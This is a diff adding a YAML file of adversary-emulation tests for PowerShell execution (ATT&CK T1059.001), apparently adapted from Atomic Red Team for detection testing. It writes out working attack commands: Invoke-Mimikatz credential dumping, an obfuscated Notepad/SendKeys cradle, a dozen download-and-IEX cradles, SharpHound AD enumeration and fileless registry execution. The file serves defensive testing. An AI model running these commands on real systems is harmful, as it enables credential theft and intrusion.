@@ -1,0 +1,1234 @@
+attack_technique: T1059.001
+display_name: "Command and Scripting Interpreter: PowerShell"
+tactics: [execution]
+description: |
+  Adversaries use PowerShell, the scripting shell built into every modern
+  version of Windows, to run commands, download and run code in memory, and
+  automate every stage of an intrusion. Because PowerShell is trusted,
+  signed and present everywhere, its use blends in with normal administration.
+
+  Attackers often obfuscate what they run, most commonly by passing a
+  Base64-encoded script to -EncodedCommand, so the real commands are not
+  visible on the command line.
+defenses:
+  - PowerShell script block logging (event 4104) and module logging, which record the decoded script.
+  - AMSI with an endpoint protection product that inspects scripts before they run.
+  - Constrained Language Mode with application control (WDAC or AppLocker).
+  - Removing PowerShell 2.0, which bypasses AMSI and script block logging.
+tests:
+  - id: 1072d6d1-e596-4e1d-a93b-335d18a34ab9
+    name: Encoded PowerShell command
+    description: >
+      Runs a harmless script block through powershell.exe -EncodedCommand.
+      Attackers encode commands to hide them from casual review and simple
+      command-line matching. The script only prints the run ID.
+    source:
+      type: original
+    platforms: [windows]
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        $script = 'Write-Output "SimTest encoded command #{run_id}"'
+        $encoded = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($script))
+        $output = powershell.exe -NoProfile -NonInteractive -EncodedCommand $encoded 2>&1 | Out-String
+        Write-Output $output
+        if ($output -notmatch 'SimTest encoded command') { Write-Error "encoded command did not run (blocked?)"; exit 1 }
+    success_criteria: "The child powershell.exe decodes and runs the command and prints the SimTest marker."
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Decode the Base64 (UTF-16LE) and review the script and its parent process.
+      false_positives: Some management agents and installers use encoded commands. Baseline by parent process.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+
+  - id: ffe8c8d6-0a20-4fa6-a609-31d029ff58d6
+    name: Invoke-Mimikatz loaded as a module from disk
+    description: |
+      Imports PowerSploit's Invoke-Mimikatz.ps1 as a PowerShell module from a staged copy and runs -DumpCreds. Prints credentials, so its output is never stored. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: f3132740-55bc-48c4-bcc0-758a459cd027
+      art_name: Mimikatz
+      changes: The script comes from the hash-pinned manifest instead of being downloaded at run time; output is never
+        stored; fails unless credentials are read.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: very-common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: invoke-mimikatz
+    execute:
+      shell: powershell
+      command: |
+        Import-Module "#{tool:invoke-mimikatz}"
+        $output = Invoke-Mimikatz -DumpCreds 2>&1 | Out-String
+        Write-Output $output
+        if ($output -notmatch 'Authentication Id') { Write-Error "Invoke-Mimikatz read no logon sessions (blocked?)"; exit 1 }
+    sensitive_output: true
+    success_criteria: Invoke-Mimikatz runs and lists at least one logon session ("Authentication Id").
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up; the staged script stays in the SimTest tools folder"
+    analyst_notes:
+      triage: Script block logging (4104) and AMSI show Invoke-Mimikatz; powershell.exe opening lsass.exe confirms
+        it ran.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: 1a85e89e-05f0-4824-80bb-7229216903d6
+    name: BloodHound collection with SharpHound.ps1 loaded from disk
+    description: |
+      Imports the SharpHound PowerShell ingestor from a staged copy and runs Invoke-BloodHound, which enumerates Active Directory and writes a BloodHound.zip. Needs a domain-joined host that can reach a domain controller.
+    source:
+      type: art
+      art_guid: a21bb23e-e677-4ee7-af90-6931b57b6350
+      art_name: Run BloodHound from local disk
+      changes: SharpHound.ps1 comes from the hash-pinned manifest; output goes to its own folder; skipped on hosts
+        that are not domain-joined; success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      output_folder:
+        description: Folder the BloodHound.zip is written to.
+        type: path
+        default: $env:TEMP\simtest-bloodhound
+    dependencies:
+      - tool: sharphound-ps1
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The host is joined to an Active Directory domain
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{output_folder}" | Out-Null
+        Import-Module "#{tool:sharphound-ps1}"
+        try { Invoke-BloodHound -OutputDirectory "#{output_folder}" } catch { Write-Error $_; exit 1 }
+        Start-Sleep -Seconds 5
+        if (-not (Get-ChildItem -Path "#{output_folder}" -Filter *BloodHound.zip -ErrorAction SilentlyContinue)) { Write-Error "no BloodHound.zip was written"; exit 1 }
+    success_criteria: SharpHound finishes enumeration and writes a *BloodHound.zip into output_folder.
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "#{output_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{output_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Bursts of LDAP queries and SMB session enumeration from one workstation; script block logging shows
+        Invoke-BloodHound.
+      false_positives: Authorised AD assessments.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/BloodHoundAD/BloodHound
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: c8a301b0-ae2c-4d33-a229-96192bc632ed
+    name: BloodHound collection loaded into memory with a download cradle
+    description: |
+      Downloads SharpHound.ps1 straight into memory with (New-Object Net.WebClient).DownloadString and runs Invoke-BloodHound. The download is the behaviour under test, so it fetches from the URL in the url input (pinned to a fixed commit; point it at an internal server if you prefer). Needs a domain-joined host.
+    source:
+      type: art
+      art_guid: bf8c1441-4674-4dab-8e4e-39d93d08f9b7
+      art_name: Run Bloodhound from Memory using Download Cradle
+      changes: URL is an input; skipped when not domain-joined or the URL is unreachable; output goes to its own folder;
+        success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      url:
+        description: Where SharpHound.ps1 is downloaded from.
+        type: url
+        default: https://raw.githubusercontent.com/BloodHoundAD/BloodHound/804503962b6dc554ad7d324cfa7f2b4a566a14e2/Ingestors/SharpHound.ps1
+      output_folder:
+        description: Folder the BloodHound.zip is written to.
+        type: path
+        default: $env:TEMP\simtest-bloodhound-mem
+    dependencies:
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The host is joined to an Active Directory domain
+      - check: try { Invoke-WebRequest -Uri "#{url}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null; exit
+          0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{output_folder}" | Out-Null
+        IEX (New-Object Net.WebClient).DownloadString('#{url}')
+        try { Invoke-BloodHound -OutputDirectory "#{output_folder}" } catch { Write-Error $_; exit 1 }
+        Start-Sleep -Seconds 5
+        if (-not (Get-ChildItem -Path "#{output_folder}" -Filter *BloodHound.zip -ErrorAction SilentlyContinue)) { Write-Error "no BloodHound.zip was written"; exit 1 }
+    success_criteria: SharpHound is loaded from the network into memory, finishes enumeration and writes a *BloodHound.zip.
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "#{output_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{output_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: powershell.exe connecting to raw.githubusercontent.com (or another web host) followed by LDAP enumeration.
+        Script block logging captures the downloaded code.
+      false_positives: Authorised AD assessments.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: 3d47b828-42b4-48ee-9a0e-b6de15a7f64b
+    name: Mimikatz download cradle driven through Notepad with SendKeys
+    description: |
+      An obfuscated "Cradlecraft" one-liner that avoids PowerShell's own web APIs: it drives Notepad with SendKeys to open the Invoke-Mimikatz URL, copies the text through the clipboard, then runs it in memory. It needs an interactive desktop session, so it is skipped over WinRM. Prints credentials, so its output is never stored. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: af1800cf-9f9d-4fd1-a709-14b1e6de020d
+      art_name: Mimikatz - Cradlecraft PsSendKeys
+      changes: URL is an input; skipped without an interactive desktop or network access; output is never stored;
+        fails unless credentials are read. The one-liner is otherwise ART's.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      url:
+        description: Where Invoke-Mimikatz.ps1 is opened from.
+        type: url
+        default: https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f650520c4b1004daf8b3ec08007a0b945b91253a/Exfiltration/Invoke-Mimikatz.ps1
+    dependencies:
+      - check: if ([Environment]::UserInteractive -and (Get-Process -Id $PID).SessionId -ne 0) { exit 0 } else { exit
+          1 }
+        shell: powershell
+        description: The runner is in an interactive desktop session (not WinRM or a service)
+      - check: try { Invoke-WebRequest -Uri "#{url}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null; exit
+          0 } catch { exit 1 }
+        shell: powershell
+        description: The URL is reachable
+    execute:
+      shell: powershell
+      command: |
+        $url='#{url}';$wshell=New-Object -ComObject WScript.Shell;$reg='HKCU:\Software\Microsoft\Notepad';$app='Notepad';$props=(Get-ItemProperty $reg);[Void][System.Reflection.Assembly]::LoadWithPartialName('System.Windows.Forms');@(@('iWindowPosY',([String]([System.Windows.Forms.Screen]::AllScreens)).Split('}')[0].Split('=')[5]),@('StatusBar',0))|ForEach{SP $reg (Item Variable:_).Value[0] (Variable _).Value[1]};$curpid=$wshell.Exec($app).ProcessID;While(!($title=GPS|?{(Item Variable:_).Value.id-ieq$curpid}|ForEach{(Variable _).Value.MainWindowTitle})){Start-Sleep -Milliseconds 500};While(!$wshell.AppActivate($title)){Start-Sleep -Milliseconds 500};$wshell.SendKeys('^o');Start-Sleep -Milliseconds 500;@($url,(' '*1000),'~')|ForEach{$wshell.SendKeys((Variable _).Value)};$res=$Null;While($res.Length -lt 2){[Windows.Forms.Clipboard]::Clear();@('^a','^c')|ForEach{$wshell.SendKeys((Item Variable:_).Value)};Start-Sleep -Milliseconds 500;$res=([Windows.Forms.Clipboard]::GetText())};[Windows.Forms.Clipboard]::Clear();@('%f','x')|ForEach{$wshell.SendKeys((Variable _).Value)};If(GPS|?{(Item Variable:_).Value.id-ieq$curpid}){@('{TAB}','~')|ForEach{$wshell.SendKeys((Item Variable:_).Value)}};@('iWindowPosDY','iWindowPosDX','iWindowPosY','iWindowPosX','StatusBar')|ForEach{SP $reg (Item Variable:_).Value $props.((Variable _).Value)};IEX($res);$output=invoke-mimikatz -dumpcr | Out-String
+        Write-Output $output
+        if ($output -notmatch 'Authentication Id') { Write-Error "Invoke-Mimikatz read no logon sessions (blocked?)"; exit 1 }
+    sensitive_output: true
+    success_criteria: Notepad fetches the script, it runs from the clipboard in memory, and Mimikatz lists at least
+      one logon session.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The one-liner restores Notepad's settings itself; nothing else is written"
+    analyst_notes:
+      triage: notepad.exe making web requests, powershell.exe using SendKeys and the clipboard, then AMSI or 4104
+        events for Invoke-Mimikatz.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: b33a7e82-26d7-4b04-901f-d31f6a82e772
+    name: Download cradle with the MsXml2.ServerXmlHttp COM object
+    description: |
+      Starts powershell.exe with -exec bypass and uses the MsXml2.ServerXmlHttp COM object to fetch a benign script, then runs it with IEX. The script only prints "Download Cradle test success!".
+    source:
+      type: art
+      art_guid: 388a7340-dbc1-4c9d-8e59-b75ad8c6d5da
+      art_name: Powershell MsXml COM object - with prompt
+      changes: The payload URL is pinned to a fixed ART commit instead of master; skipped when unreachable; success
+        is checked in the output.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      url:
+        description: Benign PowerShell payload to download and run.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1059.001/src/test.ps1
+    dependencies:
+      - check: try { Invoke-WebRequest -Uri "#{url}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null; exit
+          0 } catch { exit 1 }
+        shell: powershell
+        description: The payload URL is reachable
+    execute:
+      shell: cmd
+      command: powershell.exe -exec bypass -noprofile "$comMsXml=New-Object -ComObject MsXml2.ServerXmlHttp;$comMsXml.Open('GET','#{url}',$False);$comMsXml.Send();IEX
+        $comMsXml.ResponseText" 2>&1 | findstr /c:"Download Cradle test success" || exit /b 1
+    success_criteria: The downloaded payload runs and prints "Download Cradle test success!".
+    cleanup:
+      shell: cmd
+      command: echo Nothing to clean up
+    analyst_notes:
+      triage: powershell.exe loading msxml3/msxml6 and making HTTP requests, with script block logging showing IEX
+        of the response.
+      false_positives: Rare in PowerShell; some legacy scripts use MsXml for web calls.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: 4807dd83-ffd6-4998-b1de-e90db6c185c8
+    name: Download cradle that runs a command from an XML document
+    description: |
+      Starts powershell.exe with -exec bypass, loads a remote XML document with System.Xml.XmlDocument, and runs the command stored in one of its elements. The command only prints "Download Cradle test success!".
+    source:
+      type: art
+      art_guid: 4396927f-e503-427b-b023-31049b9b09a6
+      art_name: Powershell XML requests
+      changes: The payload URL is pinned to a fixed ART commit instead of master; skipped when unreachable; success
+        is checked in the output.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      url:
+        description: Benign XML payload to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1059.001/src/test.xml
+    dependencies:
+      - check: try { Invoke-WebRequest -Uri "#{url}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null; exit
+          0 } catch { exit 1 }
+        shell: powershell
+        description: The payload URL is reachable
+    execute:
+      shell: cmd
+      command: '"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -exec bypass -noprofile "$Xml = (New-Object
+        System.Xml.XmlDocument);$Xml.Load(''#{url}'');$Xml.command.a.execute | IEX" 2>&1 | findstr /c:"Download Cradle
+        test success" || exit /b 1'
+    success_criteria: The command inside the downloaded XML runs and prints "Download Cradle test success!".
+    cleanup:
+      shell: cmd
+      command: echo Nothing to clean up
+    analyst_notes:
+      triage: powershell.exe fetching XML over HTTP and piping element text to Invoke-Expression (visible in 4104).
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: 0c778ac8-bf83-4827-8390-89dfcba29396
+    name: Download cradle through mshta.exe and a remote scriptlet
+    description: |
+      Runs mshta.exe with inline JavaScript that loads a remote scriptlet (GetObject "script:" moniker). The scriptlet starts a new PowerShell window that prints "Download Cradle test success!" and waits for Enter; cleanup closes it.
+    source:
+      type: art
+      art_guid: 8a2ad40b-12c7-4b25-8521-2737b0a415af
+      art_name: Powershell invoke mshta.exe download
+      changes: The scriptlet URL is pinned to a fixed ART commit; launched from PowerShell through cmd.exe /c as in
+        ART; success is confirmed by finding the PowerShell process the scriptlet starts; cleanup closes that window.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      url:
+        description: Benign scriptlet to load.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1059.001/src/mshta.sct
+    dependencies:
+      - check: try { Invoke-WebRequest -Uri "#{url}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null; exit
+          0 } catch { exit 1 }
+        shell: powershell
+        description: The scriptlet URL is reachable
+    execute:
+      shell: powershell
+      command: |
+        & "$env:SystemRoot\System32\cmd.exe" /c "mshta.exe javascript:a=GetObject('script:#{url}').Exec();close()"
+        Start-Sleep -Seconds 5
+        $child = Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | Where-Object { $_.CommandLine -like '*Download Cradle test success*' }
+        if (-not $child) { Write-Error "the scriptlet did not start PowerShell (blocked?)"; exit 1 }
+    success_criteria: mshta loads the remote scriptlet and it starts the PowerShell window that prints the success
+      message.
+    cleanup:
+      shell: powershell
+      command: |
+        Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | Where-Object { $_.CommandLine -like '*Download Cradle test success*' } |
+            ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+      verify: |
+        $left = Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | Where-Object { $_.CommandLine -like '*Download Cradle test success*' }
+        if ($left) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'mshta.exe with a javascript: command line, network connections from mshta.exe, and mshta.exe spawning
+        powershell.exe.'
+      false_positives: Very rare.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://attack.mitre.org/techniques/T1218/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: 758d8b55-d9e0-4a62-bc40-703f15416e0c
+    name: Eleven PowerShell download cradles in a row
+    description: |
+      Runs the PowerShell download cradles from ART's Invoke-DownloadCradle.ps1 one after another, each in its own powershell.exe: WebClient DownloadString, DownloadData, OpenRead and DownloadFile; Invoke-WebRequest; Invoke-RestMethod; the WinHttp COM object; HttpWebRequest; inline C# compiled with Add-Type; BITS; and certutil. Each fetches a benign script that prints "Download Cradle test success!". The output lists which cradles ran, which is useful for tuning detections one method at a time.
+    source:
+      type: art
+      art_guid: cc50fa2a-a4be-42af-a88f-e347ba0bf4d7
+      art_name: Powershell Invoke-DownloadCradle
+      changes: 'ART''s manual test (run Invoke-DownloadCradle.ps1 in the ISE) is automated. The script''s cache clearing
+        is left out because it deletes the user''s whole %TEMP%, browser cache and AppData\Roaming\Microsoft\Office
+        before every cradle. Left out: the precompiled-assembly cradle (an opaque byte array that cannot be reviewed),
+        the DNS cradle (it queries a third-party domain), the Office, IE, regsvr32 and wmic cradles (they need extra
+        software or belong to other techniques), and the mshta cradle, which has its own test above.'
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      url:
+        description: Benign PowerShell payload every cradle downloads.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1059.001/src/test.ps1
+      download_file:
+        description: Where the cradles that write to disk save the payload.
+        type: path
+        default: $env:TEMP\simtest-cradle.ps1
+    dependencies:
+      - check: try { Invoke-WebRequest -Uri "#{url}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null; exit
+          0 } catch { exit 1 }
+        shell: powershell
+        description: The payload URL is reachable
+    execute:
+      shell: powershell
+      command: |
+        $url = '#{url}'
+        $file = "#{download_file}"
+        $cradles = [ordered]@{
+            'WebClient DownloadString' = "IEX (New-Object Net.WebClient).DownloadString('$url')"
+            'WebClient DownloadData'   = "[System.Text.Encoding]::ASCII.GetString((New-Object Net.WebClient).DownloadData('$url')) | IEX"
+            'WebClient OpenRead'       = "`$sr=New-Object System.IO.StreamReader((New-Object Net.WebClient).OpenRead('$url'));`$res=`$sr.ReadToEnd();`$sr.Close();`$res | IEX"
+            'WebClient DownloadFile'   = "(New-Object Net.WebClient).DownloadFile('$url','$file'); Get-Content '$file' | IEX"
+            'Invoke-WebRequest'        = "(IWR '$url' -UseBasicParsing).Content | IEX"
+            'Invoke-RestMethod'        = "(IRM '$url') | IEX"
+            'WinHttp COM object'       = "`$c=New-Object -ComObject WinHttp.WinHttpRequest.5.1;`$c.Open('GET','$url',`$false);`$c.Send();IEX `$c.ResponseText"
+            'HttpWebRequest'           = "`$sr=New-Object IO.StreamReader([System.Net.HttpWebRequest]::Create('$url').GetResponse().GetResponseStream());`$res=`$sr.ReadToEnd();`$sr.Close();IEX `$res"
+            'Inline C# (Add-Type)'     = "Add-Type 'using System.Net;public class SimTestCradle{public static string Get(string u){return (new WebClient()).DownloadString(u);}}';IEX ([SimTestCradle]::Get('$url'))"
+            'BITS transfer'            = "Start-BitsTransfer '$url' '$file'; Get-Content '$file' | IEX"
+            'certutil'                 = "`$null=certutil /urlcache /f '$url' '$file'; Get-Content '$file' | IEX"
+        }
+        $failed = @()
+        foreach ($name in $cradles.Keys) {
+            Remove-Item -Path $file -Force -ErrorAction SilentlyContinue
+            $out = powershell.exe -ExecutionPolicy Bypass -NoProfile -Command $cradles[$name] 2>&1 | Out-String
+            if ($out -match 'Download Cradle test success') { Write-Output "ran      $name" } else { Write-Output "FAILED   $name"; $failed += $name }
+        }
+        Remove-Item -Path $file -Force -ErrorAction SilentlyContinue
+        if ($failed) { Write-Error ("cradles that did not run (blocked?): " + ($failed -join ', ')); exit 1 }
+    success_criteria: All eleven cradles download the benign payload and it prints "Download Cradle test success!"
+      each time.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item -Path "#{download_file}" -Force -ErrorAction SilentlyContinue
+        certutil -urlcache '#{url}' delete | Out-Null
+      verify: if (Test-Path "#{download_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: powershell.exe network connections, script block logging (4104) showing download APIs piped to IEX,
+        and certutil or BITS jobs fetching scripts.
+      false_positives: Installers and admin scripts download files, but rarely pipe them to Invoke-Expression.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: cc02b2d4-9c83-4e87-9102-81448d707aa8
+    name: Fileless PowerShell payload stored in the registry
+    description: |
+      Stores a Base64-encoded PowerShell command in a registry value under HKCU\Software\Classes, then reads, decodes and runs it with IEX, as fileless malware does. The payload only writes a marker file to %SystemRoot%\Temp.
+    source:
+      type: art
+      art_guid: fa050f5e-bc75-4230-af73-b6fd7852cd73
+      art_name: PowerShell Fileless Script Execution
+      changes: Registry key, value and marker file are renamed to SimTest (the payload is re-encoded to match); success
+        checks the marker file; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        # Encoded payload: Set-Content -path "$env:SystemRoot/Temp/simtest-marker.txt" -value "Hello from SimTest"
+        reg.exe add "HKEY_CURRENT_USER\Software\Classes\SimTestFileless" /v SimTest /t REG_SZ /d "U2V0LUNvbnRlbnQgLXBhdGggIiRlbnY6U3lzdGVtUm9vdC9UZW1wL3NpbXRlc3QtbWFya2VyLnR4dCIgLXZhbHVlICJIZWxsbyBmcm9tIFNpbVRlc3Qi" /f | Out-Null
+        iex ([Text.Encoding]::ASCII.GetString([Convert]::FromBase64String((gp 'HKCU:\Software\Classes\SimTestFileless').SimTest)))
+        if (-not (Test-Path "$env:SystemRoot\Temp\simtest-marker.txt")) { Write-Error "the payload from the registry did not run"; exit 1 }
+    success_criteria: The decoded payload from the registry runs and writes simtest-marker.txt to %SystemRoot%\Temp.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item -Path "$env:SystemRoot\Temp\simtest-marker.txt" -Force -ErrorAction SilentlyContinue
+        Remove-Item -Path "HKCU:\Software\Classes\SimTestFileless" -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "$env:SystemRoot\Temp\simtest-marker.txt") { exit 1 }
+        if (Test-Path "HKCU:\Software\Classes\SimTestFileless") { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: Long Base64 strings written to registry values, and PowerShell reading a registry value straight into
+        FromBase64String and IEX.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://attack.mitre.org/techniques/T1027/011/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: 3109c5ba-88b5-437e-8220-8eef19bdcee0
+    name: PowerShell code run from an NTFS alternate data stream
+    description: |
+      Hides a PowerShell command in an alternate data stream (ADS) of a text file, reads it back and runs it with Invoke-Expression. The command only prints "Stream Data Executed".
+    source:
+      type: art
+      art_guid: 8e5c5532-1181-4c1d-bb79-b3a9f5dbd680
+      art_name: NTFS Alternate Data Stream Access
+      changes: The file path is quoted so paths with spaces work; success checks the stream's command really ran;
+        cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      ads_file:
+        description: File that carries the alternate data stream.
+        type: path
+        default: $env:TEMP\simtest_ads.txt
+    dependencies:
+      - check: if ((Get-Volume -DriveLetter $env:HOMEDRIVE[0]).FileSystem -contains "NTFS") { exit 0 } else { exit
+          1 }
+        shell: powershell
+        description: The home drive is NTFS
+    execute:
+      shell: powershell
+      command: |
+        Add-Content -Path "#{ads_file}" -Value 'Write-Host "Stream Data Executed"' -Stream 'streamCommand'
+        $streamcommand = Get-Content -Path "#{ads_file}" -Stream 'streamcommand'
+        $out = Invoke-Expression $streamcommand 6>&1 | Out-String
+        Write-Output $out
+        if ($out -notmatch 'Stream Data Executed') { Write-Error "the command from the stream did not run"; exit 1 }
+    success_criteria: The command stored in the alternate data stream runs and prints "Stream Data Executed".
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "#{ads_file}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{ads_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Get-Content or Set-Content with -Stream in script block logs, and Sysmon event 15 (FileCreateStreamHash)
+        for unusual stream names.
+      false_positives: Zone.Identifier streams are normal; others are rare.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://attack.mitre.org/techniques/T1564/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: b9a75a88-ca03-4488-ad01-848b64a8eba1
+    name: PowerShell remoting session created and used
+    description: |
+      Opens a PowerShell remoting session (WinRM) to a host, by default this one, runs a command through it, and does some simple local activity. Needs PowerShell remoting enabled. --install-prereqs runs Enable-PSRemoting, which permanently changes the host's WinRM configuration.
+    source:
+      type: art
+      art_guid: 7c1acec2-78fa-4305-a3e0-db2a54cddecd
+      art_name: PowerShell Session Creation and Use
+      changes: Runs a command through the session (ART only opens it) and closes it afterwards (ART leaves it open);
+        success checks the session works; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      hostname_to_connect:
+        description: Host to connect to.
+        type: string
+        default: $env:COMPUTERNAME
+    dependencies:
+      - check: try { New-PSSession -ComputerName "#{hostname_to_connect}" -ErrorAction Stop | Remove-PSSession; exit
+          0 } catch { exit 1 }
+        install: Enable-PSRemoting -Force
+        shell: powershell
+        description: PowerShell remoting is enabled on the target (install step runs Enable-PSRemoting)
+    execute:
+      shell: powershell
+      command: |
+        $session = New-PSSession -ComputerName "#{hostname_to_connect}" -ErrorAction SilentlyContinue
+        if (-not $session) { Write-Error "could not open a PowerShell remoting session"; exit 1 }
+        $remote = Invoke-Command -Session $session -ScriptBlock { $env:COMPUTERNAME }
+        Remove-PSSession $session
+        Test-Connection $env:COMPUTERNAME -Count 1 | Out-Null
+        Set-Content -Path "$env:TEMP\simtest-pssession.txt" -Value "SimTest PowerShell Session Creation and Use"
+        Get-Content -Path "$env:TEMP\simtest-pssession.txt"
+        Remove-Item -Force "$env:TEMP\simtest-pssession.txt"
+        if (-not $remote) { Write-Error "the remote command returned nothing"; exit 1 }
+        Write-Output "Remote session ran on $remote"
+    success_criteria: A remoting session opens, a command runs through it and returns the remote computer name.
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "$env:TEMP\simtest-pssession.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-pssession.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: wsmprovhost.exe starting on the target, WinRM operational events, and 4624 network logons. Check who
+        connected from where.
+      false_positives: Administrators and management tools use remoting routinely; baseline source hosts and accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
